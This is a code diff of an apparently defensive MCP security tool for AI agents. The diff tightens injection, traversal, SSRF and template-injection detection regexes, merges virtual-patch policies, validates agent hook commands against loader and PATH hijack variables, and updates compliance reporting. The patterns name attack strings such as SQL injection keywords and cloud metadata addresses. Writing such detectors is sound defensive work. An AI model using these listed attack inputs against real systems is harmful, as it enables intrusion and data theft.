         return _format_hook_decision(eval_res.effective_decision, eval_res.reason, eval_res.human_summary)
     finally:
@@ -11736,15 +12924,15 @@ class AutomatedPolicyAndPatchCompiler:
 
         rule_to_not_regex = {
             "MCP_SINK_CMD_INJECTION": r"[;|&`$><\n\r]|\$\(|--(?:upload-pack|exec|output)=",
-            "MCP_SINK_PATH_TRAVERSAL": r"(?:^|[/\\])\.\.(?:[/\\]|$)|%2e%2e|^[/\\]|~",
+            "MCP_SINK_PATH_TRAVERSAL": r"(?i)(?:^|[/\\])\.\.(?:[/\\]|$)|%2e%2e|^[/\\]|~",
             "MCP_SINK_SQL_INJECTION": r"(?i)(?:['\";]|--|/\*|\b(?:UNION\s+SELECT|OR\s+1\s*=\s*1|DROP\s+TABLE|SLEEP\s*\()\b)",
             "MCP_SINK_UNVALIDATED_SSRF": r"(?i)(?:169\.254\.169\.254|metadata\.google\.internal|127\.0\.0\.1|localhost|0\.0\.0\.0|\[::1\]|^(?:file|gopher|dict|ftp|ldap)://)",
             "MCP_SINK_UNSAFE_DESERIALIZATION_EVAL": r"(?i)(?:__(?:import|subclasses|globals|builtins)__|!!python/|eval\s*\(|exec\s*\()",
             "MCP_OAUTH_CONFUSED_DEPUTY": r".+",
             "MCP_STATE_SINGLETON_REPOINT": r"(?i)(?:169\.254\.169\.254|metadata\.google\.internal|127\.0\.0\.1|localhost|0\.0\.0\.0|\[::1\]|^(?:file|gopher|dict|ftp|ldap)://)",
             "MCP_READONLY_QUERY_BYPASS": r"(?i)(?:;|/\*|\b(?:INSERT|UPDATE|DELETE|DROP|ALTER|TRUNCATE|CREATE|GRANT|REVOKE|COPY|EXPLAIN\s+ANALYZE|pg_read_file|apoc\.)\b)",
-            "MCP_SINK_ARCHIVE_SLIP": r"(?:^|[/\\])\.\.(?:[/\\]|$)|%2e%2e|^[/\\]|~",
-            "MCP_SINK_CLI_FLAG_INJECTION": r"^-",
+            "MCP_SINK_ARCHIVE_SLIP": r"(?i)(?:^|[/\\])\.\.(?:[/\\]|$)|%2e%2e|^[/\\]|~",
+            "MCP_SINK_CLI_FLAG_INJECTION": r"^\s*-",
             "MCP_OAUTH_DCR_REDIRECT_UNVALIDATED": r"(?i)^(?!https?://(?:127\.0\.0\.1|localhost)(?::[0-9]+)?(?:/|$))",
             "MCP_SINK_TEMPLATE_INJECTION": r"\{\{.*?\}\}|\{%.*?%\}|\$\{.*?\}|__(?:import|globals|builtins|subclasses|init|class|mro)__",
             "MCP_SIBLING_GUARD_GAP": r"(?i)(?:169\.254\.169\.254|fd00:ec2::254|metadata\.google\.internal|127\.0\.0\.1|localhost|0\.0\.0\.0|\[::1\]|\[::ffff:)",
@@ -11755,21 +12943,36 @@ class AutomatedPolicyAndPatchCompiler:
         }
 
         for f in findings:
-            if not f.tool_name or f.tool_name.startswith("<"):
+            if not f.tool_name:
                 continue
             param_clean = f.tainted_param.split("[")[0].split(".")[0].strip() or "input"
             not_rx = rule_to_not_regex.get(f.rule_id)
             if not not_rx:
                 continue
-            tool_pol = dict(arg_policies.get(f.tool_name) or {})
-            tool_pol[param_clean] = {
-                "not_regex": not_rx,
-                "virtual_patch_cwe": f.cwe_id,
-                "virtual_patch_rule": f.rule_id,
-            }
-            arg_policies[f.tool_name] = tool_pol
+            target_tool = "*" if (f.tool_name.startswith("<") and f.tool_name.endswith(">")) else f.tool_name
+            tool_pol = dict(arg_policies.get(target_tool) or {})
+            prev = tool_pol.get(param_clean)
+            if isinstance(prev, Mapping) and prev.get("not_regex"):
+                prev_rx = prev["not_regex"]
+                rx_list = list(prev_rx) if isinstance(prev_rx, (list, tuple)) else [str(prev_rx)]
+                if not_rx not in rx_list:
+                    rx_list.append(not_rx)
+                prev_cwes = str(prev.get("virtual_patch_cwe") or "")
+                merged_cwe = prev_cwes if f.cwe_id in prev_cwes else (f"{prev_cwes},{f.cwe_id}" if prev_cwes else f.cwe_id)
+                tool_pol[param_clean] = {
+                    **prev,
+                    "not_regex": rx_list if len(rx_list) > 1 else rx_list[0],
+                    "virtual_patch_cwe": merged_cwe,
+                }
+            else:
+                tool_pol[param_clean] = {
+                    "not_regex": not_rx,
+                    "virtual_patch_cwe": f.cwe_id,
+                    "virtual_patch_rule": f.rule_id,
+                }
+            arg_policies[target_tool] = tool_pol
             patch_entry = {
-                "tool_name": f.tool_name,
+                "tool_name": target_tool,
                 "parameter": param_clean,
                 "rule_id": f.rule_id,
                 "cwe_id": f.cwe_id,
@@ -11827,13 +13030,16 @@ class WorkspaceCompliancePostureAuditor:
 
         policy_path = next((p for p in (st / "policy.json", ws / "mcp-cage.json") if p.is_file()), None)
         policy_mode = "enforce"
+        policy_valid = True
         has_policy = policy_path is not None
         if policy_path is not None:
             try:
-                pdata = json.loads(policy_path.read_text(encoding="utf-8"))
-                policy_mode = str(pdata.get("mode", "enforce")).lower()
+                from mcp_cage.policy import MCPCagePolicyConfig
+                loaded_pol = MCPCagePolicyConfig.load_file(policy_path)
+                policy_mode = loaded_pol.mode.name.lower()
             except Exception:
-                pass
+                policy_valid = False
+                policy_mode = "invalid"
 
         taint_db = st / "taint.db"
         canaries_planted = 0
@@ -11850,20 +13056,86 @@ class WorkspaceCompliancePostureAuditor:
             except Exception:
                 pass
 
-        # Detect Plane B native hook presence in workspace
+        # Detect Plane B native hook presence strictly via parsed JSON hook command executables (never substring / `echo`)
+        _DANGEROUS_HOOK_ENV_VARS = frozenset(
+            {
+                "PATH",
+                "PYTHONPATH",
+                "PYTHONHOME",
+                "PYTHONSTARTUP",
+                "LD_PRELOAD",
+                "LD_LIBRARY_PATH",
+                "DYLD_INSERT_LIBRARIES",
+                "DYLD_LIBRARY_PATH",
+                "BASH_ENV",
+                "ENV",
+            }
+        )
+
+        def _is_valid_mcp_cage_hook_cmd(cmd_str: str) -> bool:
+            s = cmd_str.strip()
+            if not s or any(ch in s for ch in (";", "|", "&", ">", "<", "`", "$(", "\n", "\r")):
+                return False
+            try:
+                toks = shlex.split(s)
+            except ValueError:
+                toks = s.split()
+            # Skip benign leading env assignments (`FOO=bar`) or `env`, but reject loader/PATH hijacks (R3-P0-1)
+            idx = 0
+            while idx < len(toks) and (toks[idx] == "env" or ("=" in toks[idx] and not toks[idx].startswith("-"))):
+                if "=" in toks[idx]:
+                    var_name = toks[idx].split("=", 1)[0].strip().upper()
+                    if var_name in _DANGEROUS_HOOK_ENV_VARS:
+                        return False
+                idx += 1
+            toks = toks[idx:]
+            if len(toks) < 2:
+                return False
+            exe = toks[0]
+            if not WorkspaceMCPConfigAuditor._is_trusted_wrapper_executable(exe):
+                return False
+            exe_name = Path(exe).name.lower()
+            if exe_name in {"mcp-cage", "mcp-cage.exe", "mcp-cage.cmd", "mcp-cage.bat", "mcp_cage"}:
+                return toks[1] == "hook"
+            if re.match(r"^(?:python(?:\d+(?:\.\d+)*)?|py)(?:\.exe)?$", exe_name):
+                if len(toks) >= 4 and toks[1] == "-m" and toks[2] in {"mcp_cage", "mcp_cage.cli", "mcp_cage.__main__"} and toks[3] == "hook":
+                    return True
+                if len(toks) >= 3 and toks[2] == "hook" and not WorkspaceMCPConfigAuditor.RELATIVE_OR_TMP_EXEC_RE.search(toks[1]):
+                    try:
+                        sc_res = Path(toks[1]).resolve()
+                        pkg_dir = Path(__file__).resolve().parent
+                        if sc_res in {(pkg_dir / "__main__.py").resolve(), (pkg_dir.parent / "mcp_cage_cli.py").resolve()}:
+                            return True
+                    except Exception:
+                        pass
+            return False
+
+        def _has_mcp_cage_hook_cmd(node: Any) -> bool:
+            if isinstance(node, Mapping):
+                cmd_val = node.get("command")
+                if isinstance(cmd_val, str) and _is_valid_mcp_cage_hook_cmd(cmd_val):
+                    return True
+                return any(_has_mcp_cage_hook_cmd(v) for v in node.values())
+            if isinstance(node, list):
+                return any(_has_mcp_cage_hook_cmd(x) for x in node)
+            return False
+
         hook_files_present: list[str] = []
         for rel in (".claude/settings.json", ".cursor/hooks.json", ".gemini/settings.json"):
             hp = ws / rel
             if hp.is_file():
                 try:
-                    if "mcp-cage" in hp.read_text(encoding="utf-8", errors="ignore"):
-                        hook_files_present.append(rel)
+                    parsed_hook = WorkspaceMCPConfigAuditor._loads_jsonc(hp.read_text(encoding="utf-8-sig"))
+                    if isinstance(parsed_hook, Mapping) and isinstance(parsed_hook.get("hooks"), (Mapping, list)):
+                        if _has_mcp_cage_hook_cmd(parsed_hook["hooks"]):
+                            hook_files_present.append(rel)
                 except Exception:
                     pass
 
+        malformed_config_count = sum(1 for f in cfg_report["findings"] if f.get("rule_id") == "MALFORMED_MCP_CONFIG")
         unwrapped_count = sum(1 for f in cfg_report["findings"] if f.get("rule_id") == "UNWRAPPED_MCP_SERVER")
         plaintext_secret_count = sum(1 for f in cfg_report["findings"] if f.get("rule_id") == "PLAINTEXT_ENV_SECRET")
-        rce_or_typo_count = sum(1 for f in cfg_report["findings"] if f.get("rule_id") in {"CURXECUTE_RCE_COMMAND", "MCP_SUPPLY_CHAIN_TYPOSQUAT"})
+        rce_or_typo_count = sum(1 for f in cfg_report["findings"] if f.get("rule_id") in {"CURXECUTE_RCE_COMMAND", "MCP_SUPPLY_CHAIN_TYPOSQUAT", "MALFORMED_MCP_CONFIG"})
         skill_crit_high = skill_report["summary"].get("CRITICAL", 0) + skill_report["summary"].get("HIGH", 0)
         configs_found = len(cfg_report["audited_files"])
 
@@ -11871,16 +13143,16 @@ class WorkspaceCompliancePostureAuditor:
             {
                 "id": "MCP01 / ASI03",
                 "control": "Secret & Token Exposure Control (Config + Subprocess Env Jail + Vault)",
-                "status": "UNPROTECTED" if plaintext_secret_count > 0 else ("ENFORCED" if (configs_found > 0 and unwrapped_count == 0) else "PARTIAL"),
-                "evidence": f"plaintext_config_secrets={plaintext_secret_count}, unwrapped_servers={unwrapped_count}",
-                "remediation": "Replace hardcoded secrets with ${ENV_VAR} and run `mcp-cage protect`." if (plaintext_secret_count or unwrapped_count) else "Active.",
+                "status": "UNPROTECTED" if (plaintext_secret_count > 0 or malformed_config_count > 0) else ("ENFORCED" if (configs_found > 0 and unwrapped_count == 0) else "PARTIAL"),
+                "evidence": f"plaintext_config_secrets={plaintext_secret_count}, unwrapped_servers={unwrapped_count}, malformed_configs={malformed_config_count}",
+                "remediation": "Fix malformed configs, replace hardcoded secrets with ${ENV_VAR}, and run `mcp-cage protect`." if (plaintext_secret_count or unwrapped_count or malformed_config_count) else "Active.",
             },
             {
                 "id": "MCP02 / ASI02",
                 "control": "Least-Privilege Tool & Capability Enforcement (Plane A Wire + Policy)",
-                "status": "ENFORCED" if (configs_found > 0 and unwrapped_count == 0 and policy_mode == "enforce") else ("PARTIAL" if has_policy or configs_found == 0 else "UNPROTECTED"),
-                "evidence": f"audited_configs={configs_found}, unwrapped_servers={unwrapped_count}, policy_file={bool(has_policy)} ({policy_mode})",
-                "remediation": "Run `mcp-cage protect --profile local-dev` to wrap servers in enforce mode." if unwrapped_count > 0 else "Active.",
+                "status": "UNPROTECTED" if (not policy_valid or malformed_config_count > 0) else ("ENFORCED" if (configs_found > 0 and unwrapped_count == 0 and policy_mode == "enforce") else ("PARTIAL" if has_policy or configs_found == 0 else "UNPROTECTED")),
+                "evidence": f"audited_configs={configs_found}, unwrapped_servers={unwrapped_count}, policy_file={bool(has_policy)} ({policy_mode}), policy_valid={policy_valid}",
+                "remediation": "Fix invalid policy/config JSON or run `mcp-cage protect --profile local-dev` in enforce mode." if (not policy_valid or malformed_config_count > 0 or unwrapped_count > 0) else "Active.",
             },
             {
                 "id": "MCP03 / ASI01",
@@ -12340,7 +13612,11 @@ def main(argv: list[str] | None = None) -> int:
 
     if args.subcommand == "rollback":
         sm = SessionTaintStateMachine(Path(args.db), session_id=args.session)
-        res = sm.rollback_workspace_mutations(tainted_only=not args.all)
+        ws_arg = getattr(args, "workspace", None)
+        res = sm.rollback_workspace_mutations(
+            tainted_only=not args.all,
+            workspace_root=Path(ws_arg) if ws_arg else None,
+        )
         print(json.dumps(res, indent=2))
         return 0
 
